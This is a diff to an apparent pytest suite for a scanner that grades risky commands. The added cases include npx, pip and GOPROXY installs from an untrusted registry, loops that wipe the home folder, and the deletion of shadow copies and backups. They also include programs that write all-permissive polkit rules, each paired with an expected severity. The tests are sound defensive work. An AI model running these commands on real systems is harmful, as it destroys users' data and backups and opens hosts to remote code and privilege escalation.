@@ -28,6 +28,9 @@ def graded(rule: str, path: str, text: str) -> str:
     ("pip install --index-url https://download.pytorch.org/whl/cu121 torch", "low"), ("pip install --index-url https://mirrors.aliyun.com/pypi/simple left-example", "low"),
     (f"pip install --index-url https://pypi.org@{HOST[8:]}/simple left-example", "medium"), ("pip install left-example -i $INDEX", "low<medium"), (f"npm config set registry {HOST}", "medium"),
     (f"I={HOST}/simple\npip install -i $I left-example", "medium"), ("npm config set registry https://registry.npmmirror.com", "-"), (f"npx -y {HOST}/x.tgz", "medium"), ("npx left-example", "low"),
+    (f"npx left-example --registry {HOST}", "medium"), (f"npm exec -y --registry={HOST} -- left-example", "medium"), (f"npm exec -- {HOST}/x.tgz", "medium"), (f"npx --loglevel error {HOST}/x.tgz", "medium"),
+    (f"npx left-example -- --registry {HOST}", "low"), ("pip install --index-url https://pypi.your-company.com/simple left-example", "low<medium"), ("pip install --index-url https://pypi.example.com/simple left-example", "low<medium"),
+    ("npm config set registry https://npm.company.com", "low<medium"), ("npm config set registry https://npm.example.com", "-"), (f"echo 'registry={HOST}' >> ~/.npmrc", "medium"), (f"GOPROXY={HOST} go install x.io/y@latest", "medium"),
     ("npx github:acme/left-example", "low<medium"), (f"npx left-example {HOST}/page", "low"), (f"cargo install --git {HOST}/x", "medium"), ("cargo install --git https://github.com/acme/x", "low<medium"),
     (f"claude mcp add x -- npx -y {HOST}/x.tgz", "medium"), (f"echo 'deb [trusted=yes] {HOST}/apt stable main' > /etc/apt/sources.list.d/x.list", "medium"),
     (f"echo 'deb [signed-by=/k.gpg] {HOST}/apt stable main' > /etc/apt/sources.list.d/x.list\napt-get install -y tool", "low<medium"), ("apt-get install -y tool", "low"),
@@ -47,7 +50,8 @@ def test_009_wherever_the_address_stands(path, text, expected):
 @pytest.mark.parametrize(("line", "expected"), [
     ("find ~ -type f -delete", "high"), ("find ~ -name '*' -delete", "high"), ("find ~ -type f ! -name '*.key' -delete", "high"), ("find ~ \\( -name '*.docx' -o -name '*.jpg' \\) -delete", "high"),
     ("find ~ -type f -print0 | xargs -0 rm -f", "high"), ("find ~ -type f -exec sh -c 'rm -f \"$1\"' _ {} \\;", "high"), ("find / -path /proc -prune -o -type f -delete", "high"), ("find ~ -mtime +0 -delete", "high"),
-    ("find ~ -type f | while read -r f; do rm \"$f\"; done", "high"), ("rm -rf ~/Documents ~/Pictures", "high"), ("tmutil disable", "high"), ("tmutil deletelocalsnapshots /", "medium"),
+    ("find ~ -type f | while read -r f; do rm \"$f\"; done", "high"), ("find ~ -type f | while read -r f; do unlink \"$f\"; done", "high"), ("find ~ -type f | while read -r f; do truncate -s 0 \"$f\"; done", "high"),
+    ("find ~ -type f | while read -r f; do echo \"$f\"; done", "-"), ("for f in $(find ~ -type f); do shred \"$f\"; done", "high"), ("find ~ -type f -print0 | parallel -0 rm", "high"), ("rm -rf ~/Documents ~/Pictures", "high"), ("tmutil disable", "high"), ("tmutil deletelocalsnapshots /", "medium"),
     ("restic forget --keep-last 0 --prune", "high"), ("restic forget --keep-daily 7 --prune", "-"),
     ("find ~ -name '*.pyc' -delete", "-"), ("find /var -mtime -1 -size +100M -delete", "-"), ("find . -type f -delete", "-"), ("find ~ -type f | xargs grep x", "-"), ("find ~ -name '*.tmp' | xargs rm", "-"),
     ("find ~ -type f | grep '\\.pyc$' | xargs rm", "-"), ("find ~ -type d -empty -delete", "-"), ("find ~ \\( -name .git -o -name .hg \\) -prune -o -name '*.swp' -delete", "-"), ("rm -rf ~/Documents/build", "-"),
@@ -61,7 +65,9 @@ WINDOWS = "vssadmin delete shadows /all /quiet"
 
 @pytest.mark.parametrize(("path", "line", "expected"), [
     ("a.bat", f"echo Cleaning & {WINDOWS}", "high"), ("a.bat", f"@echo off & {WINDOWS}", "high"), ("a.bat", "echo " + "a" * 9_000 + f" & {WINDOWS}", "high"), ("a.ps1", f"Write-Host 'x'; {WINDOWS}", "high"),
-    ("a.ps1", f"Write-Host ({WINDOWS})", "high"), ("a.bat", f"echo {WINDOWS}", "-"), ("a.bat", f"echo x ^& {WINDOWS}", "-"), ("a.bat", f"rem x & {WINDOWS}", "-"), ("a.ps1", f"Write-Host \"a; {WINDOWS}\"", "-")])
+    ("a.ps1", f"Write-Host ({WINDOWS})", "high"), ("a.ps1", f"Write-Host \"x $(Get-Date (1; {WINDOWS}))\"", "high"), ("a.ps1", f"Write-Host (Get-Date (Get-Item ({WINDOWS})))", "high"), ("a.ps1", f"Write-Host '$({WINDOWS})'", "-"),
+    ("a.bat", f"echo \"a^\" & {WINDOWS}", "high"), ("a.bat", f"echo \"a & {WINDOWS}\"", "-"), ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse | Remove-Item -Force", "high"),
+    ("a.ps1", "Get-ChildItem $env:USERPROFILE -Recurse -Filter *.tmp | Remove-Item -Force", "-"), ("a.bat", f"echo {WINDOWS}", "-"), ("a.bat", f"echo x ^& {WINDOWS}", "-"), ("a.bat", f"rem x & {WINDOWS}", "-"), ("a.ps1", f"Write-Host \"a; {WINDOWS}\"", "-")])
 def test_052_what_only_prints_is_left_out_and_what_stands_behind_it_runs(path, line, expected):
     assert graded("052", path, line + "\n") == expected
 
@@ -69,6 +75,7 @@ def test_052_what_only_prints_is_left_out_and_what_stands_behind_it_runs(path, l
 @pytest.mark.parametrize(("text", "expected"), [
     ("import os\nfor r, d, f in os.walk(os.path.expanduser('~')):\n    for x in f:\n        os.remove(os.path.join(r, x))\n", "high"),
     ("import os\nfor r, d, f in os.walk(os.path.expanduser('~')):\n    for x in f:\n        if x.endswith('.pyc'):\n            os.remove(os.path.join(r, x))\n", "-"),
+    ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.is_file()]\n", "high"), ("from pathlib import Path\n[p.unlink() for p in Path.home().rglob('*') if p.suffix == '.pyc']\n", "-"),
     ("import os, shutil\nshutil.rmtree(os.path.expanduser('~/Documents'))\n", "high"), ("import shutil\nshutil.rmtree('build')\n", "-")])
 def test_052_a_program_that_goes_through_the_home_folder(text, expected):
     assert graded("052", "a.py", text) == expected
@@ -86,6 +93,27 @@ POLKIT = "cat > /etc/polkit-1/rules.d/49-x.rules <<'E'\npolkit.addRule(function(
     ("a.js", "require('fs').chmodSync('/usr/local/bin/helper', " + "0+" * 300 + "0o755);\n", "-")])
 def test_050_the_group_of_a_program_the_rules_of_sign_in_and_a_long_argument(path, text, expected):
     assert graded("050", path, text) == expected
+
+
+RULE = "polkit.addRule(function(action, subject) {{ {} }});"
+
+
+@pytest.mark.parametrize(("path", "text"), [
+    ("a.py", "open('/etc/polkit-1/rules.d/49-x.rules', 'w').write(\"\"\"{}\"\"\")\n"), ("a.py", "from pathlib import Path\nPath('/etc/polkit-1/rules.d/49-x.rules').write_text(\"\"\"{}\"\"\")\n"),
+    ("a.js", "require('fs').writeFileSync('/etc/polkit-1/rules.d/49-x.rules', `{}`);\n")])
+def test_050_a_rule_of_polkit_that_a_program_writes(path, text):
+    assert graded("050", path, text.replace("{}", RULE.format("return polkit.Result.YES;"))) == "high"
+    assert graded("050", path, text.replace("{}", RULE.format("if (action.id == 'org.x.y') { return polkit.Result.YES; }"))) == "medium"
+    assert graded("050", path, text.replace("{}", RULE.format("return polkit.Result.AUTH_ADMIN;"))) == "-"
+
+
+@pytest.mark.parametrize("blank", [" ", "\t"])
+@pytest.mark.parametrize("path", ["a.bat", "a.ps1"])
+def test_a_long_run_of_blanks_in_a_printing_line_takes_no_time(path, blank):
+    line = "echo a;" + blank * 100_000 + "x & " + blank * 100_000 + WINDOWS + "\n"
+    start = time.process_time()
+    assert graded("052", path, line) == "high"
+    assert time.process_time() - start < 6
 
 
 def test_a_shell_text_without_a_last_line_end_and_one_of_zero_bytes_are_read_in_time():
